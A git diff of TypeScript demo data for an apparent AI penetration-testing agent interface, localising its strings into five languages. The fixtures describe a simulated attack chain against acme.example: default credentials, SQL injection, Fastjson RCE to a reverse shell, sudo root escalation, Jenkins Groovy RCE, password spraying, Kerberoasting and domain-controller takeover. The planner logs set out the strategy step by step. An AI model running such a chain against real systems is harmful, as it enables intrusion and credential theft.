@@ -1318,7 +1336,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fa4",
       type: "fact",
-      payload: P({ summary: "反弹 shell 成功：www-data@dmz-web01(10.0.20.15)，位于 DMZ 段" }),
+      payload: P({ summary: L("反弹 shell 成功：www-data@dmz-web01(10.0.20.15)，位于 DMZ 段","Reverse shell succeeded: www-data@dmz-web01 (10.0.20.15), in the DMZ segment","Reverse shell получен: www-data@dmz-web01 (10.0.20.15), сегмент DMZ","リバースシェル成功：www-data@dmz-web01(10.0.20.15)、DMZ セグメント","리버스 셸 성공: www-data@dmz-web01(10.0.20.15), DMZ 구간") }),
       priority: 0,
       state: "open",
       origin: "work#7",
@@ -1327,7 +1345,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fa5",
       type: "fact",
-      payload: P({ summary: "sudo -l：(ALL) NOPASSWD: /usr/bin/python3 → 可提权 root" }),
+      payload: P({ summary: L("sudo -l：(ALL) NOPASSWD: /usr/bin/python3 → 可提权 root","sudo -l: (ALL) NOPASSWD: /usr/bin/python3 — root escalation possible","sudo -l: (ALL) NOPASSWD: /usr/bin/python3 — возможно повышение до root","sudo -l：(ALL) NOPASSWD: /usr/bin/python3 → root 昇格可","sudo -l: (ALL) NOPASSWD: /usr/bin/python3 → root 승격 가능") }),
       priority: 0,
       state: "open",
       origin: "work#8",
@@ -1336,7 +1354,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fa6",
       type: "fact",
-      payload: P({ summary: "立足点第二网卡直连内网 10.10.10.0/24（跨越 DMZ 边界）" }),
+      payload: P({ summary: L("立足点第二网卡直连内网 10.10.10.0/24（跨越 DMZ 边界）","The foothold's second NIC reaches 10.10.10.0/24 directly (across the DMZ boundary)","Вторая NIC плацдарма смотрит в 10.10.10.0/24 (за границей DMZ)","足がかりの第2NICが内部 10.10.10.0/24 に直結（DMZ 境界越え）","거점의 두 번째 NIC가 내부 10.10.10.0/24 직결(DMZ 경계 넘음)") }),
       priority: 0,
       state: "open",
       origin: "work#9",
@@ -1345,7 +1363,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fa7",
       type: "fact",
-      payload: P({ summary: "内网存活：10.10.10.10 DC01(域控) / 10.10.10.5 FS01(SMB) / 10.10.10.20 JENKINS" }),
+      payload: P({ summary: L("内网存活：10.10.10.10 DC01(域控) / 10.10.10.5 FS01(SMB) / 10.10.10.20 JENKINS","Live internal hosts: 10.10.10.10 DC01 (domain controller) / 10.10.10.5 FS01 (SMB) / 10.10.10.20 JENKINS","Живые узлы: 10.10.10.10 DC01 (контроллер домена) / 10.10.10.5 FS01 (SMB) / 10.10.10.20 JENKINS","内部存活：10.10.10.10 DC01(ドメコン) / 10.10.10.5 FS01(SMB) / 10.10.10.20 JENKINS","내부 생존: 10.10.10.10 DC01(도메인 컨트롤러) / 10.10.10.5 FS01(SMB) / 10.10.10.20 JENKINS") }),
       priority: 0,
       state: "open",
       origin: "work#9",
@@ -1354,7 +1372,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fa8",
       type: "fact",
-      payload: P({ summary: "JENKINS 控制台 /script 无鉴权，可直接执行 Groovy" }),
+      payload: P({ summary: L("JENKINS 控制台 /script 无鉴权，可直接执行 Groovy","JENKINS console /script has no authentication — Groovy executes directly","Консоль JENKINS /script без аутентификации — Groovy исполняется напрямую","JENKINS コンソール /script は無認証。Groovy を直接実行可","JENKINS 콘솔 /script 무인증, Groovy 직접 실행 가능") }),
       priority: 0,
       state: "open",
       origin: "work#11",
@@ -1363,7 +1381,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fa9",
       type: "fact",
-      payload: P({ summary: "从 Jenkins 凭据库导出域账号 acme\\svc_deploy 明文口令" }),
+      payload: P({ summary: L("从 Jenkins 凭据库导出域账号 acme\\svc_deploy 明文口令","Exported plaintext password of domain account acme\\svc_deploy from the Jenkins credential store","Из хранилища Jenkins экспортирован пароль доменной УЗ acme\\svc_deploy","Jenkins の凭証ストアからドメイン acme\\svc_deploy の平文パスを抽出","Jenkins 자격증명 저장소에서 도메인 계정 acme\\svc_deploy 평문 암호 추출") }),
       priority: 0,
       state: "open",
       origin: "work#11",
@@ -1372,7 +1390,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fa10",
       type: "fact",
-      payload: P({ summary: "Kerberoast 到 svc_sql 的 TGS，hashcat 破出口令 Sql@2020" }),
+      payload: P({ summary: L("Kerberoast 到 svc_sql 的 TGS，hashcat 破出口令 Sql@2020","Kerberoasted svc_sql's TGS; hashcat cracked the password Sql@2020","Получен TGS svc_sql; hashcat вскрыл пароль Sql@2020","svc_sql の TGS を取得、hashcat で Sql@2020 を解読","svc_sql TGS 획득, hashcat으로 Sql@2020 크랙") }),
       priority: 0,
       state: "open",
       origin: "work#12",
@@ -1383,7 +1401,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fi1",
       type: "finding",
-      payload: P({ summary: "后台默认口令 admin/admin123" }),
+      payload: P({ summary: L("后台默认口令 admin/admin123","Admin panel default credentials admin/admin123","Дефолтные креды админки admin/admin123","管理画面の既定パス admin/admin123","관리자 기본 계정 admin/admin123") }),
       priority: 0,
       state: "confirmed",
       origin: "work#2",
@@ -1392,7 +1410,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fi2",
       type: "finding",
-      payload: P({ summary: "SQL 注入（search q）可读 acme_prod 库" }),
+      payload: P({ summary: L("SQL 注入（search q）可读 acme_prod 库","SQL injection (search q) can read the acme_prod database","SQLi (search q) читает базу acme_prod","SQLi（search q）で acme_prod DB が読める","SQL 인젝션(search q)으로 acme_prod DB 읽기 가능") }),
       priority: 0,
       state: "confirmed",
       origin: "work#4",
@@ -1401,7 +1419,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fi3",
       type: "finding",
-      payload: P({ summary: "IDOR：/v1/orders?id= 可越权读他人订单" }),
+      payload: P({ summary: L("IDOR：/v1/orders?id= 可越权读他人订单","IDOR: /v1/orders?id= reads other users' orders","IDOR: /v1/orders?id= читает чужие заказы","IDOR：/v1/orders?id= で他ユーザーの注文が読める","IDOR: /v1/orders?id=로 타인 주문 읽기 가능") }),
       priority: 0,
       state: "confirmed",
       origin: "work#5",
@@ -1410,7 +1428,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fiSrc",
       type: "finding",
-      payload: P({ summary: "源码泄露 + 硬编码数据库凭据（sa/Acme@2021）" }),
+      payload: P({ summary: L("源码泄露 + 硬编码数据库凭据（sa/Acme@2021）","Source disclosure + hard-coded DB credentials (sa/Acme@2021)","Утечка исходников + захардкоженные креды БД (sa/Acme@2021)","ソース漏洩＋ハードコードDB凭証（sa/Acme@2021）","소스 유출 + 하드코딩 DB 자격증명(sa/Acme@2021)") }),
       priority: 0,
       state: "confirmed",
       origin: "workG",
@@ -1419,7 +1437,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fiRce",
       type: "finding",
-      payload: P({ summary: "shop Fastjson 反序列化 RCE，获得服务器命令执行" }),
+      payload: P({ summary: L("shop Fastjson 反序列化 RCE，获得服务器命令执行","shop Fastjson deserialization RCE — command execution on the server","shop Fastjson deserialization RCE — исполнение команд на сервере","shop Fastjson デシリアライズRCE、サーバーでコマンド実行","shop Fastjson 역직렬화 RCE, 서버 명령 실행") }),
       priority: 0,
       state: "confirmed",
       origin: "work#7",
@@ -1428,7 +1446,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fiPriv",
       type: "finding",
-      payload: P({ summary: "DMZ 立足点本地提权至 root（sudo NOPASSWD 错配）" }),
+      payload: P({ summary: L("DMZ 立足点本地提权至 root（sudo NOPASSWD 错配）","Local root escalation on the DMZ foothold (sudo NOPASSWD misconfiguration)","Локальное повышение до root на DMZ (ошибка sudo NOPASSWD)","DMZ足がかりでのローカル root 昇格（sudo NOPASSWD 誤設定）","DMZ 거점 로컬 root 승격(sudo NOPASSWD 오설정)") }),
       priority: 0,
       state: "confirmed",
       origin: "work#8",
@@ -1437,7 +1455,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fiJenkins",
       type: "finding",
-      payload: P({ summary: "内部 Jenkins 未授权 Groovy → 服务器 RCE" }),
+      payload: P({ summary: L("内部 Jenkins 未授权 Groovy → 服务器 RCE","Internal Jenkins unauthenticated Groovy → server RCE","Внутренний Jenkins без авторизации Groovy → RCE сервера","内部Jenkins 無認証 Groovy → サーバーRCE","내부 Jenkins 무인증 Groovy → 서버 RCE") }),
       priority: 0,
       state: "confirmed",
       origin: "work#11",
@@ -1446,7 +1464,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fiKerb",
       type: "finding",
-      payload: P({ summary: "Kerberoasting 破解域服务账号 svc_sql 口令" }),
+      payload: P({ summary: L("Kerberoasting 破解域服务账号 svc_sql 口令","Kerberoasting cracked the domain service account svc_sql password","Kerberoasting вскрыл пароль сервисной УЗ svc_sql","Kerberoasting でドメインサービスアカウント svc_sql のパスを解読","Kerberoasting으로 svc_sql 암호 크랙") }),
       priority: 0,
       state: "confirmed",
       origin: "work#12",
@@ -1455,7 +1473,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fiDC",
       type: "finding",
-      payload: P({ summary: "拿下域控 DC01（Domain Admin）—— 内部靶标达成" }),
+      payload: P({ summary: L("拿下域控 DC01（Domain Admin）—— 内部靶标达成","Domain controller DC01 compromised (Domain Admin) - objective achieved","Контроллер домена DC01 захвачен (Domain Admin) - цель достигнута","ドメコントローラ DC01 乗っ取り（Domain Admin）- 内部標的達成","도메인 컨트롤러 DC01 장악(Domain Admin) - 내부 표적 달성") }),
       priority: 0,
       state: "confirmed",
       origin: "work#13",
@@ -1466,7 +1484,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "h1",
       type: "hint",
-      payload: P({ summary: "后台是 Element-UI，优先跑默认口令表" }),
+      payload: P({ summary: L("后台是 Element-UI，优先跑默认口令表","The admin panel is Element-UI — try the default credential list first","Админка на Element-UI — начните со списка дефолтных паролей","管理画面は Element-UI。既定パスリストを優先","관리자 Element-UI. 기본 암호 목록 우선 시도") }),
       priority: 5,
       state: "consumed",
       origin: "mainagent",
@@ -1475,7 +1493,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "h2",
       type: "hint",
-      payload: P({ summary: "内网优先打 Jenkins：未授权 /script 直接 Groovy RCE" }),
+      payload: P({ summary: L("内网优先打 Jenkins：未授权 /script 直接 Groovy RCE","Hit Jenkins first inside: unauthenticated /script gives direct Groovy RCE","Внутри сначала Jenkins: неавторизованный /script даёт Groovy RCE","内部はまず Jenkins。無認証 /script で直接 Groovy RCE","내부에선 Jenkins 우선: 무인증 /script로 Groovy RCE") }),
       priority: 6,
       state: "consumed",
       origin: "mainagent",
@@ -1484,7 +1502,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "h3",
       type: "hint",
-      payload: P({ summary: "源码里那组 DB 口令拿去内网喷洒，大概率通用" }),
+      payload: P({ summary: L("源码里那组 DB 口令拿去内网喷洒，大概率通用","Spray the DB password from the source internally — likely reused","Пароль БД из исходников — на spray внутри, скорее всего подходит","ソース内の DB パスワードを内部へスプレー。共通の可能性大","소스의 DB 암호로 내부 스프레이, 재사용 가능성 높음") }),
       priority: 6,
       state: "consumed",
       origin: "mainagent",
@@ -1566,7 +1584,7 @@ export const frontier: TaskNode[] = explorationGraph.nodes.filter(
 export const activity: Activity[] = [
   // planner —— 每轮完整决策链：读态势 → 拉 worker 产出对照 → 判目标 → add_intent 派方向
   // ── 第 0 轮 · 目标拆解与首批意图（2026-07-24 09:12）──
-  { seq: 1000, worker: "planner", ts: T("2026-07-24T09:12:10Z"), kind: "round", summary: "第 0 轮 · 目标拆解" },
+  { seq: 1000, worker: "planner", ts: T("2026-07-24T09:12:10Z"), kind: "round", summary: L("第 0 轮 · 目标拆解","Round 0 · goal decomposition","Раунд 0 · декомпозиция целей","第0ラウンド・目標分解","라운드 0 · 목표 분해") },
   {
     seq: 1001,
     worker: "planner",
@@ -1603,7 +1621,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "add_intent",
     tool_use_id: "p0-ai",
-    summary: "add_intent × 4（批量派首批探索方向）",
+    summary: L("add_intent × 4（批量派首批探索方向）","add_intent × 4 (batch-dispatching the first exploration directions)","add_intent × 4 (первая партия направлений)","add_intent × 4（初回探索方向を一括投入）","add_intent × 4(첫 탐색 방향 일괄 발행)"),
     detail:
       "intents=[\n  { summary: 'acme.example 全量子域枚举 + 存活主机端口/服务识别，摸清攻击面', asset_ids: [acme.example], priority: 6 },\n  { summary: 'admin.acme.example 后台默认口令/弱口令测试（Element-UI 登录，无验证码）', asset_ids: [admin], priority: 9 },\n  { summary: 'www.acme.example/search q 参数 SQL 注入探测', asset_ids: [www], priority: 8 },\n  { summary: 'api.acme.example 订单接口越权(IDOR)测试', asset_ids: [api], priority: 8 },\n]\nparent_ids 均空（顶层全新方向，兜底连 origin fact）。",
   },
@@ -1614,7 +1632,7 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "add_intent",
     tool_use_id: "p0-ai",
-    summary: "4 intents created → ids=[i1, i2, i4, i5]，已连入 frontier",
+    summary: L("4 intents created → ids=[i1, i2, i4, i5]，已连入 frontier","4 intents created → ids=[i1, i2, i4, i5], linked into the frontier","4 намерения созданы → ids=[i1, i2, i4, i5], включены во frontier","4 intent 作成 → ids=[i1, i2, i4, i5]、frontier に接続","intent 4개 생성 → ids=[i1, i2, i4, i5], frontier 연결"),
     detail: "刻意保持路线多样：i1 侦察 + i2（g1 认证路线）+ i4/i5（g2 数据路线），2 条独立机理并行，不过早收敛。",
   },
   {
@@ -1623,18 +1641,18 @@ export const activity: Activity[] = [
     ts: T("2026-07-24T09:13:05Z"),
     kind: "text",
     summary:
-      "本轮派生首批 4 条意图：i1 资产侦察、i2 后台口令、i4 注入、i5 API 越权。g1 走 i2、g2 走 i4/i5，双目标各有独立入口在推进。等 worker 产出事实后再据血缘加码。",
+      L("本轮派生首批 4 条意图：i1 资产侦察、i2 后台口令、i4 注入、i5 API 越权。g1 走 i2、g2 走 i4/i5，双目标各有独立入口在推进。等 worker 产出事实后再据血缘加码。","This round derived the first four intents: i1 asset recon, i2 admin credentials, i4 injection, i5 API IDOR. g1 routes through i2 and g2 through i4/i5 — both goals are advancing via independent entries. Escalation follows the lineage once workers return facts.","В этом раунде порождены первые четыре намерения: i1 разведка активов, i2 креды админки, i4 инъекции, i5 API IDOR. g1 идёт через i2, g2 через i4/i5 — обе цели движутся независимыми входами. Расширение — по родословной после возврата фактов.","本ラウンドで最初の 4 intent を派生：i1 アセット偵察、i2 管理画面パス、i4 インジェクション、i5 API 越権。g1 は i2、g2 は i4/i5 経由で独立した入口が進行中。worker のファクト返却後に系譜に基づき拡大。","이번 라운드에서 첫 4개 intent 파생: i1 자산 정찰, i2 관리자 암호, i4 인젝션, i5 API IDOR. g1은 i2, g2는 i4/i5 경유로 독립 입구 진행 중. worker 팩트 반환 후 계보에 따라 확대."),
   },
 
   // ── 第 1 轮 · 攻击面加码（2026-07-25 14:12）──
-  { seq: 1100, worker: "planner", ts: T("2026-07-25T14:12:00Z"), kind: "round", summary: "第 1 轮 · 攻击面加码" },
+  { seq: 1100, worker: "planner", ts: T("2026-07-25T14:12:00Z"), kind: "round", summary: L("第 1 轮 · 攻击面加码","Round 1 · escalating the attack surface","Раунд 1 · расширение поверхности атаки","第1ラウンド・攻撃面の拡大","라운드 1 · 공격면 확대") },
   {
     seq: 1101,
     worker: "planner",
     ts: T("2026-07-25T14:12:15Z"),
     kind: "thinking",
     summary:
-      "对照 recent_facts：workG 交回 faGit「.git 可下载，git-dumper 还原出后端源码」与 faCreds「config.php 硬编码 sa/Acme@2021（疑似内网通用）」；work#6 指纹交回 fa3「shop 命中 Fastjson 1.2.24（存在已知反序列化 RCE）」。两条【材料性新机理】：① 硬编码 DB 口令可能横跨内网复用；② Fastjson 有成熟 RCE 打法。这打开一条与现有认证/注入路线【本质不同】的入口——从 shop 直接 RCE 突破进 DMZ。先拉 faGit 详情核实产物。",
+      L("对照 recent_facts：workG 交回 faGit「.git 可下载，git-dumper 还原出后端源码」与 faCreds「config.php 硬编码 sa/Acme@2021（疑似内网通用）」；work#6 指纹交回 fa3「shop 命中 Fastjson 1.2.24（存在已知反序列化 RCE）」。两条【材料性新机理】：① 硬编码 DB 口令可能横跨内网复用；② Fastjson 有成熟 RCE 打法。这打开一条与现有认证/注入路线【本质不同】的入口——从 shop 直接 RCE 突破进 DMZ。先拉 faGit 详情核实产物。","Cross-checking recent_facts: workG returned faGit \".git is downloadable, git-dumper recovered the backend source\" and faCreds \"config.php hard-codes sa/Acme@2021 (likely reused internally)\"; work#6's fingerprinting returned fa3 \"shop matches Fastjson 1.2.24 (known deserialization RCE)\". Two material new mechanisms: ① the hard-coded DB password may be reused across the internal network; ② Fastjson has a mature RCE playbook. This opens an entry fundamentally different from the current auth/injection routes — breaking straight into the DMZ via shop RCE. Pulling faGit details to verify the artifacts first.","Сверка recent_facts: workG вернул faGit «.git доступен, git-dumper восстановил исходники» и faCreds «config.php с sa/Acme@2021 (вероятно, общие внутри)»; work#6 вернул fa3 «shop — Fastjson 1.2.24 (известный deserialization RCE)». Два существенных новых механизма: ① пароль БД может быть общим внутри сети; ② у Fastjson есть зрелый RCE-плейбук. Это вход, принципиально отличный от текущих маршрутов аутентификации/инъекций — прямой прорыв в DMZ через RCE магазина. Сначала проверим артефакты через faGit.","recent_facts 照合：workG が faGit「.git がダウンロード可能、git-dumper でバックエンドソース復元」と faCreds「config.php に sa/Acme@2021 をハードコード（内部共通の可能性）」を返却。work#6 の指紋は fa3「shop が Fastjson 1.2.24 に一致（既知デシリアライズRCE あり）」を返却。【材料的な新機構】が 2 つ：① ハードコード DB パスワードは内部横断で再利用の可能性。② Fastjson には成熟した RCE 手法が存在。これは既存の認証・注入ルートと【本質的に異なる】入口 — shop から直接 RCE で DMZ へ突破。まず faGit の詳細で産物を検証します。","recent_facts 대조: workG가 faGit '.git 다운로드 가능, git-dumper로 백엔드 소스 복원'과 faCreds 'config.php에 sa/Acme@2021 하드코딩(내부 공용 추정)' 반환. work#6 지문은 fa3 'shop이 Fastjson 1.2.24 일치(알려진 역직렬화 RCE 존재)' 반환. 【실질적 신규 기제】 2가지: ① 하드코딩 DB 암호는 내부망 전반 재사용 가능성. ② Fastjson은 성숙한 RCE 플레이북 존재. 기존 인증·인젝션 경로와 【본질적으로 다른】 입구 — shop에서 직접 RCE로 DMZ 돌파. 먼저 faGit 상세로 산출물 검증."),
   },
   {
     seq: 1102,
@@ -1643,7 +1661,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "node_detail",
     tool_use_id: "p1-nd",
-    summary: "node_detail(faGit) —— 核对 workG 的源码还原产物",
+    summary: L("node_detail(faGit) —— 核对 workG 的源码还原产物","node_detail(faGit) — verifying the recovered source artifacts","node_detail(faGit) — проверка восстановленных исходников","node_detail(faGit) — ソース復元产物の照合","node_detail(faGit) - 소스 복원 산출물 대조"),
     detail: "add_intent 前先看 worker 到底还原出什么，避免凭指纹臆测方向。",
   },
   {
@@ -1664,7 +1682,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "add_intent",
     tool_use_id: "p1-ai",
-    summary: "add_intent × 2（Fastjson 突破链，串行分步先派可执行一步）",
+    summary: L("add_intent × 2（Fastjson 突破链，串行分步先派可执行一步）","add_intent × 2 (Fastjson breakout chain — dispatch the executable step first)","add_intent × 2 (цепочка Fastjson — сначала исполняемый шаг)","add_intent × 2（Fastjson 突破連鎖、実行可能ステップを先行投入）","add_intent × 2(Fastjson 돌파 체인, 실행 가능 단계 선행 발행)"),
     detail:
       "intents=[\n  { summary: 'shop.acme.example 组件指纹深挖 + Fastjson 1.2.24 CVE 精确关联(确认 gadget 链)', asset_ids: [shop], parent_ids: [fa3], priority: 7 },\n  { summary: '构造 Fastjson 反序列化 payload 触发 shop RCE，获取反弹 shell', asset_ids: [shop], parent_ids: [fa3], priority: 9 },\n]\n注：这是强依赖串行链，已 TodoWrite 记『指纹→RCE→立足点提权』三步，本轮只派前两步（提权依赖 shell 产出，下轮再派）。",
   },
@@ -1675,7 +1693,7 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "add_intent",
     tool_use_id: "p1-ai",
-    summary: "2 intents created → ids=[i7, i8]，已由 fa3 连入血缘",
+    summary: L("2 intents created → ids=[i7, i8]，已由 fa3 连入血缘","2 intents created → ids=[i7, i8], linked into the lineage via fa3","2 намерения созданы → ids=[i7, i8], вписаны в родословную через fa3","2 intent 作成 → ids=[i7, i8]、fa3 経由でリネージ接続","intent 2개 생성 → ids=[i7, i8], fa3로 계보 연결"),
   },
   {
     seq: 1106,
@@ -1692,7 +1710,7 @@ export const activity: Activity[] = [
     worker: "planner",
     ts: T("2026-07-25T20:25:00Z"),
     kind: "round",
-    summary: "第 2 轮 · 立足点已建，转内网",
+    summary: L("第 2 轮 · 立足点已建，转内网","Round 2 · foothold established, pivoting internal","Раунд 2 · плацдарм готов, идём внутрь","第2ラウンド・足がかり構築、内部へ","라운드 2 · 거점 확보, 내부 전환"),
   },
   {
     seq: 1201,
@@ -1709,7 +1727,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "node_detail",
     tool_use_id: "p2-nd",
-    summary: "node_detail(fa6) —— 确认双网卡与内网可达",
+    summary: L("node_detail(fa6) —— 确认双网卡与内网可达","node_detail(fa6) — confirming dual NICs and internal reachability","node_detail(fa6) — подтверждение двух NIC и доступности внутренней сети","node_detail(fa6) — デュアルNICと内部到達性の確認","node_detail(fa6) - 듀얼 NIC·내부 도달성 확인"),
   },
   {
     seq: 1203,
@@ -1718,7 +1736,7 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "node_detail",
     tool_use_id: "p2-nd",
-    summary: "fa6 证据：ip a → eth0 10.0.20.15(DMZ) / eth1 10.10.10.15(内网)；ping 10.10.10.10 通，跨越 DMZ 边界成立",
+    summary: L("fa6 证据：ip a → eth0 10.0.20.15(DMZ) / eth1 10.10.10.15(内网)；ping 10.10.10.10 通，跨越 DMZ 边界成立","fa6 evidence: ip a → eth0 10.0.20.15 (DMZ) / eth1 10.10.10.15 (internal); ping 10.10.10.10 succeeds — the DMZ boundary is crossed","fa6: ip a → eth0 10.0.20.15 (DMZ) / eth1 10.10.10.15 (внутрь); ping 10.10.10.10 проходит — граница DMZ преодолена","fa6 証跡：ip a → eth0 10.0.20.15(DMZ) / eth1 10.10.10.15(内部)。ping 10.10.10.10 成功、DMZ 境界を越えた","fa6 증거: ip a → eth0 10.0.20.15(DMZ) / eth1 10.10.10.15(내부); ping 성공, DMZ 경계 넘음"),
   },
   {
     seq: 1204,
@@ -1738,7 +1756,7 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "prove_goal",
     tool_use_id: "p2-pg",
-    summary: "goal g3 → met（证据 fa6 已连入）；仍有 g1/g2/g4 未达成，任务继续",
+    summary: L("goal g3 → met（证据 fa6 已连入）；仍有 g1/g2/g4 未达成，任务继续","goal g3 → met (evidence fa6 linked); g1/g2/g4 still unmet — the task continues","цель g3 → met (fa6 привязано); g1/g2/g4 ещё не выполнены — задача продолжается","goal g3 → met（証跡 fa6 接続）。g1/g2/g4 は未達成、タスク継続","goal g3 → met(증거 fa6 연결). g1/g2/g4 미달성, 작업 계속"),
   },
   {
     seq: 1206,
@@ -1747,7 +1765,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "add_intent",
     tool_use_id: "p2-ai",
-    summary: "add_intent × 4（以立足点为 pivot 展开内网横向）",
+    summary: L("add_intent × 4（以立足点为 pivot 展开内网横向）","add_intent × 4 (pivoting through the foothold for internal lateral movement)","add_intent × 4 (lateral движение через плацдарм)","add_intent × 4（足がかりを pivot に内部横展開）","add_intent × 4(거점 pivot으로 내부 횡이동 전개)"),
     detail:
       "intents=[\n  { summary: '以 dmz-web01 为 pivot 做内网 10.10.10.0/24 主机发现与端口识别', asset_ids: [dmz-web01], parent_ids: [fa6], priority: 8 },\n  { summary: '内网横向：复用硬编码口令 sa/Acme@2021 做凭据复用与密码喷洒', parent_ids: [faCreds], priority: 8 },\n  { summary: '内部 Jenkins(10.10.10.20) 未授权 /script Groovy 执行(RCE)', parent_ids: [fa6], priority: 9 },\n  { summary: '对域服务账号做 Kerberoasting 并离线破解', parent_ids: [fa6], priority: 8 },\n]\n主机发现是前置(先派)，其余三条是并行的横向探索维度。",
   },
@@ -1758,7 +1776,7 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "add_intent",
     tool_use_id: "p2-ai",
-    summary: "4 intents created → ids=[i10, i11, i12, i13]",
+    summary: L("4 intents created → ids=[i10, i11, i12, i13]","4 intents created → ids=[i10, i11, i12, i13]","4 намерения созданы → ids=[i10, i11, i12, i13]","4 intent 作成 → ids=[i10, i11, i12, i13]","intent 4개 생성 → ids=[i10, i11, i12, i13]"),
   },
   {
     seq: 1208,
@@ -1766,11 +1784,11 @@ export const activity: Activity[] = [
     ts: T("2026-07-25T20:26:20Z"),
     kind: "text",
     summary:
-      "g3 达成，攻击面从外网转入内网。已请登记 g4「内网横向，拿下内部靶标域控 DC01」，派 i10（主机发现）+ i11/i12/i13 三条并行横向。凭据复用直接锚在 faCreds 上——外网源码泄露的口令喂给内网横向。",
+      L("g3 达成，攻击面从外网转入内网。已请登记 g4「内网横向，拿下内部靶标域控 DC01」，派 i10（主机发现）+ i11/i12/i13 三条并行横向。凭据复用直接锚在 faCreds 上——外网源码泄露的口令喂给内网横向。","g3 achieved — the attack surface moves from external to internal. Registered g4 \"lateral movement, take the internal target DC01\" and dispatched i10 (host discovery) plus three parallel lateral intents i11/i12/i13. Credential reuse anchors directly on faCreds — the password leaked in the external source feeds the internal lateral movement.","g3 достигнута — поверхность атаки переходит извне внутрь. Зарегистрирована g4 «латеральное перемещение, взять внутренний DC01», направлены i10 (обнаружение хостов) и три параллельных lateral-интента i11/i12/i13. Переиспользование кредов якорится на faCreds — пароль из внешней утечки питает внутреннее перемещение.","g3 達成、攻撃面は外部から内部へ移行。g4「内部横展開で内部標的 DC01 を奪取」を登録させ、i10（ホスト発見）＋i11/i12/i13 の 3 本の並行横展開 intent を投入。凭証の使い回しは faCreds に直接アンカー — 外部ソース漏洩のパスワードを内部横展開へ投入。","g3 달성, 공격면이 외부에서 내부로 전환. g4 '내부 횡이동으로 내부 표적 DC01 장악' 등록, i10(호스트 발견) + i11/i12/i13 3개 병렬 횡이동 intent 투입. 자격증명 재사용은 faCreds에 직접 앵커 — 외부 소스 유출 암호를 내부 횡이동에 투입."),
   },
 
   // ── 第 3 轮 · 靶标达成复盘（2026-07-26 00:25）──
-  { seq: 1300, worker: "planner", ts: T("2026-07-26T00:25:00Z"), kind: "round", summary: "第 3 轮 · 靶标达成复盘" },
+  { seq: 1300, worker: "planner", ts: T("2026-07-26T00:25:00Z"), kind: "round", summary: L("第 3 轮 · 靶标达成复盘","Round 3 · review: objective achieved","Раунд 3 · разбор: цель достигнута","第3ラウンド・標的達成の振り返り","라운드 3 · 표적 달성 복기") },
   {
     seq: 1301,
     worker: "planner",
@@ -1786,7 +1804,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "list_findings",
     tool_use_id: "p3-lf",
-    summary: "list_findings —— 核对 DC01 沦陷的确认证据",
+    summary: L("list_findings —— 核对 DC01 沦陷的确认证据","list_findings — verifying the confirmation evidence for the DC01 compromise","list_findings — проверка доказательств компрометации DC01","list_findings —— DC01 陥落の確認証跡を照合","list_findings - DC01 장악 확인 증거 대조"),
   },
   {
     seq: 1303,
@@ -1816,7 +1834,7 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "prove_goal",
     tool_use_id: "p3-pg",
-    summary: "goal g4 → met；系统提示：g2 仍 open，非最后一个目标，任务未整体收官",
+    summary: L("goal g4 → met；系统提示：g2 仍 open，非最后一个目标，任务未整体收官","goal g4 → met; system note: g2 is still open and is not the last goal — the task has not closed overall","цель g4 → met; система: g2 всё ещё open и не последняя — задача не закрыта","goal g4 → met。システム表示：g2 は未達のまま、最終目標ではないため全体終了せず","goal g4 → met. 시스템: g2 미해결, 마지막 목표가 아니어서 전체 종료 아님"),
   },
   {
     seq: 1306,
@@ -1833,7 +1851,7 @@ export const activity: Activity[] = [
     worker: "planner",
     ts: T("2026-07-26T03:55:00Z"),
     kind: "round",
-    summary: "第 4 轮 · 后台达成，收敛 g2",
+    summary: L("第 4 轮 · 后台达成，收敛 g2","Round 4 · admin panel done, converging on g2","Раунд 4 · админка взята, сходится на g2","第4ラウンド・管理画面達成、g2 に収束","라운드 4 · 관리자 달성, g2 수렴"),
   },
   {
     seq: 1401,
@@ -1861,7 +1879,7 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "prove_goal",
     tool_use_id: "p4-pg",
-    summary: "goal g1 → met；剩余未达成：g2",
+    summary: L("goal g1 → met；剩余未达成：g2","goal g1 → met; remaining unmet: g2","цель g1 → met; осталось: g2","goal g1 → met。残り未達成：g2","goal g1 → met. 미달성 잔여: g2"),
   },
   {
     seq: 1404,
